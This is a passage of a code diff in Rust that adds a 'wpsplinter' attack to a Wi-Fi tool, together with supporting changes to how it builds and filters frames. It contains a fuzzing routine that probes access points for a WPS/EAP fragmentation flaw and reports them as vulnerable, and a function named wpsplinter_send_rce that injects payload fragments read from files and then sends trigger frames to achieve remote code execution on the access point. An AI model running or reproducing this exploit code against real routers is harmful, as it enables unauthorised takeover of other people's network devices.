+            let e2 = build_eap_fragment(eap_id.wrapping_add(1), opcode::WSC_MSG, flags, if flags & 2 != 0 { Some(0xFFFF) } else { None }, &huge);
+            let f2 = build_data_frame(&bssid, &ctx.our_mac, &e2);
+            eprintln!("[wpsplinter] fuzz flags={} payload={} frame={}", flags, len, f2.len());
+            tx_frame_repeat(shared, &f2, tx_opts, 2);
+            inc_frames_sent(info);
+            thread::sleep(Duration::from_millis(120));
+        }
+        thread::sleep(Duration::from_secs(2));
+        return;
+    }
+    let deadline = Instant::now() + Duration::from_secs(5);
+    while Instant::now() < deadline && running.load(Ordering::SeqCst) {
+        let rem = deadline.saturating_duration_since(Instant::now()).min(Duration::from_millis(1200));
+        let Some(d) = wait_for_eap(reader, &bssid, rem, running) else { continue; };
+        inc_frames_received(info);
+        if d.len() >= 14 {
+            eprintln!("[wpsplinter] got eap code={} id={} type={} op={} flags={} len={}", d[0], d[1], d[4], d[12], d[13], d.len());
+            if d[0] == 1 && d[4] == 254 {
+                if d[12] == opcode::WSC_START { continue; }
+                if d[12] == opcode::WSC_FRAG_ACK { eprintln!("[wpsplinter] RESULT=VULNERABLE (FRAG_ACK)"); } else { eprintln!("[wpsplinter] RESULT=VULNERABLE_OR_RESPONSE op={}", d[12]); }
+                return;
+            }
+        }
+    }
+    eprintln!("[wpsplinter] RESULT=NOT_VULN");
+}
+
+fn wpsplinter_send_rce(
+    shared: &SharedAdapter,
+    reader: &crate::pipeline::PipelineSubscriber,
+    bssid: MacAddress,
+    ctx: &EnrolleeCtx,
+    running: &Arc<AtomicBool>,
+    tx_opts: &TxOptions,
+    info: &Arc<Mutex<WpsInfo>>,
+    eap_timeout: Duration,
+) {
+    let f1 = std::env::var("ATLAS_WPS_FRAG1").ok().and_then(|p| std::fs::read(p).ok());
+    let f2 = std::env::var("ATLAS_WPS_FRAG2").ok().and_then(|p| std::fs::read(p).ok());
+    let (Some(frag1), Some(frag2)) = (f1, f2) else { eprintln!("[wpsplinter] missing frag files"); return; };
+    let mut eap_id = ctx.eap_id;
+    let mut frag_ack = false;
+    for attempt in 0..3 {
+        let eap1 = build_eap_fragment(eap_id, opcode::WSC_MSG, 0x03, Some(0xFFFF), &frag1);
+        let frame1 = build_data_frame(&bssid, &ctx.our_mac, &eap1);
+        reader.drain();
+        tx_frame_repeat(shared, &frame1, tx_opts, 1);
+        inc_frames_sent(info);
+        eprintln!("[wpsplinter] sent frag1 attempt={} id={} len={}", attempt, eap_id, frame1.len());
+        let deadline = Instant::now() + eap_timeout.min(Duration::from_secs(5));
+        while Instant::now() < deadline && running.load(Ordering::SeqCst) {
+            let rem = deadline.saturating_duration_since(Instant::now()).min(Duration::from_millis(1000));
+            if let Some(d) = wait_for_eap(reader, &bssid, rem, running) {
+                inc_frames_received(info);
+                if let Some(wsc) = parse_eap_wsc(&d) {
+                    if wsc.op_code == opcode::WSC_FRAG_ACK {
+                        eap_id = wsc.id;
+                        frag_ack = true;
+                        eprintln!("[wpsplinter] FRAG_ACK id={}", eap_id);
+                        break;
+                    }
+                }
+            }
+        }
+        if frag_ack { break; }
+    }
+    if !frag_ack { eprintln!("[wpsplinter] no FRAG_ACK; aborting RCE"); return; }
+    let eap2 = build_eap_fragment(eap_id, opcode::WSC_MSG, 0x00, None, &frag2);
+    let frame2 = build_data_frame(&bssid, &ctx.our_mac, &eap2);
+    tx_frame_repeat(shared, &frame2, tx_opts, 1);
+    inc_frames_sent(info);
+    eprintln!("[wpsplinter] sent frag2 id={} len={}", eap_id, frame2.len());
+    thread::sleep(Duration::from_millis(500));
+    for attempt in 0..5u8 {
+        let trig = vec![0u8; 16];
+        let eap = build_eap_fragment(eap_id.wrapping_add(1 + attempt), opcode::WSC_MSG, 0x00, None, &trig);
+        let frame = build_data_frame(&bssid, &ctx.our_mac, &eap);
+        let _ = shared.tx_frame(&frame, tx_opts);
+        inc_frames_sent(info);
+        thread::sleep(Duration::from_millis(100));
+    }
+    thread::sleep(Duration::from_secs(2));
+    eprintln!("[wpsplinter] RCE frames delivered");
+}
+
 fn build_eapol_start_frame(bssid: &MacAddress, our_mac: &MacAddress) -> Vec<u8> {
     let mut buf = Vec::with_capacity(24 + 8 + 4);
 
@@ -2636,8 +3584,8 @@ fn build_eapol_start_frame(bssid: &MacAddress, our_mac: &MacAddress) -> Vec<u8> 
     // LLC/SNAP (EAPOL ethertype 0x888E)
     buf.extend_from_slice(&[0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8E]);
 
-    // EAPOL header: Version=1, Type=1 (Start), Body Length=0
-    buf.push(0x01); // Version
+    // EAPOL header: Version=1/2, Type=1 (Start), Body Length=0
+    buf.push(if std::env::var("ATLAS_EAPOL_V1").is_ok() { 0x01 } else { 0x02 }); // Version
     buf.push(0x01); // Type: EAPOL-Start
     buf.push(0x00); // Body length high
     buf.push(0x00); // Body length low
@@ -2645,7 +3593,17 @@ fn build_eapol_start_frame(bssid: &MacAddress, our_mac: &MacAddress) -> Vec<u8> 
     buf
 }
 
+fn tx_frame_repeat(shared: &SharedAdapter, frame: &[u8], tx_opts: &TxOptions, copies: usize) {
+    for i in 0..copies {
+        let _ = shared.tx_frame(frame, tx_opts);
+        if i + 1 < copies {
+            thread::sleep(Duration::from_millis(20));
+        }
+    }
+}
+
 fn build_data_frame(bssid: &MacAddress, our_mac: &MacAddress, eap_data: &[u8]) -> Vec<u8> {
+    static DATA_SEQ: std::sync::atomic::AtomicU16 = std::sync::atomic::AtomicU16::new(0);
     let mut buf = Vec::with_capacity(24 + 8 + 4 + eap_data.len());
 
     // 802.11 Data header (ToDS)
@@ -2660,15 +3618,17 @@ fn build_data_frame(bssid: &MacAddress, our_mac: &MacAddress, eap_data: &[u8]) -
     buf.extend_from_slice(our_mac.as_bytes());
     // Addr3 = DA (AP)
     buf.extend_from_slice(bssid.as_bytes());
-    // Seq Control
-    buf.push(0x00);
-    buf.push(0x00);
+    // Seq Control (incrementing sequence number)
+    let seq = DATA_SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed) & 0x0FFF;
+    let sc = (seq << 4).to_le_bytes();
+    buf.push(sc[0]);
+    buf.push(sc[1]);
 
     // LLC/SNAP (8 bytes)
     buf.extend_from_slice(&[0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8E]);
 
     // EAPOL header (4 bytes)
-    buf.push(0x01); // Version
+    buf.push(if std::env::var("ATLAS_EAPOL_V1").is_ok() { 0x01 } else { 0x02 }); // Version
     buf.push(0x00); // Type: EAP Packet
     buf.push((eap_data.len() >> 8) as u8);
     buf.push(eap_data.len() as u8);
@@ -2715,7 +3675,7 @@ fn wait_for_eap(
     timeout: Duration,
     running: &Arc<AtomicBool>,
 ) -> Option<Vec<u8>> {
-    use crate::core::parsed_frame::{FrameBody, DataPayload};
+    use crate::core::parsed_frame::{FrameBody, DataPayload, DataDirection};
     use crate::protocol::eapol::{self as eapol_parser, ParsedEapol};
     use std::io::Write;
 
@@ -2742,9 +3702,10 @@ fn wait_for_eap(
 
             // Log ALL frame types we see
             match &frame.body {
-                FrameBody::Data { bssid: b, payload, .. } => {
+                FrameBody::Data { bssid: b, payload, direction, .. } => {
                     data_count += 1;
                     let is_our_bssid = b == bssid;
+                    let is_from_ap = *direction == DataDirection::FromAp;
                     if let Some(ref mut f) = dbg {
                         let _ = writeln!(f, "  [{}] DATA bssid={} ours={} payload={:?} raw_len={}",
                             frame_count, b, is_our_bssid,
@@ -2784,7 +3745,7 @@ fn wait_for_eap(
                     // Check for EAP packet from our BSSID
                     if let DataPayload::Eapol(ParsedEapol::Eap { .. }) = payload {
                         eapol_count += 1;
-                        if !is_our_bssid { continue; }
+                        if !is_our_bssid || !is_from_ap { continue; }
 
                         if let Some(ref mut f) = dbg {
                             let _ = writeln!(f, "  >>> MATCH! EAP from our BSSID");
